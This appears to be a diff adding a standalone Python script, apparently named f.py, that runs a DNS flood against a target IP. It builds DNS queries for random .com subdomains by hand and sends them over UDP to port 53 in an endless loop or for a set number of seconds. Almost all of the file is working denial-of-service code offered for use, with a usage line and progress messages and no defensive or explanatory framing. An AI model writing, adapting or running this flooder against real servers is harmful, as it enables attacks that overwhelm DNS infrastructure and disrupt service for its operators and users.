@@ -1,0 +1,54 @@
+#!/usr/bin/python
+import socket
+import random
+import sys
+import time
+from colorama import Fore, Style, init
+
+init(autoreset=True)
+
+if len(sys.argv) == 1:
+    sys.exit(f'{Fore.RED}Usage: f.py ip length(0=forever){Style.RESET_ALL}')
+
+def dns_flood():
+    ip = sys.argv[1]
+    duration = int(sys.argv[2])
+    port = 53
+
+    end_time = time.time() + duration if duration > 0 else None
+
+    print(f'{Fore.YELLOW}Starting DNS flood on {Fore.CYAN}{ip}:{port}{Fore.YELLOW} for {Fore.CYAN}{duration if duration > 0 else "infinite"} seconds{Style.RESET_ALL}')
+
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+
+    def build_dns_query():
+        domain = ''.join(random.choice('abcdefghijklmnopqrstuvwxyz') for _ in range(10)) + '.com'
+        transaction_id = random.randint(0, 65535).to_bytes(2, byteorder='big')
+        flags = b'\x01\x00'  # standard query
+        questions = b'\x00\x01'
+        answer_rrs = b'\x00\x00'
+        authority_rrs = b'\x00\x00'
+        additional_rrs = b'\x00\x00'
+
+        query = b''
+        for part in domain.split('.'):
+            query += bytes([len(part)]) + part.encode()
+        query += b'\x00'  # end of domain
+        query += b'\x00\x01'  # QTYPE=A
+        query += b'\x00\x01'  # QCLASS=IN
+
+        return transaction_id + flags + questions + answer_rrs + authority_rrs + additional_rrs + query
+
+    while True:
+        if end_time is None or time.time() < end_time:
+            try:
+                dns_query = build_dns_query()
+                sock.sendto(dns_query, (ip, port))
+            except Exception as e:
+                print(f'{Fore.RED}Error: {e}{Style.RESET_ALL}')
+        else:
+            break
+
+    print(f'{Fore.GREEN}DNS Flood complete.{Style.RESET_ALL}')
+
+dns_flood()
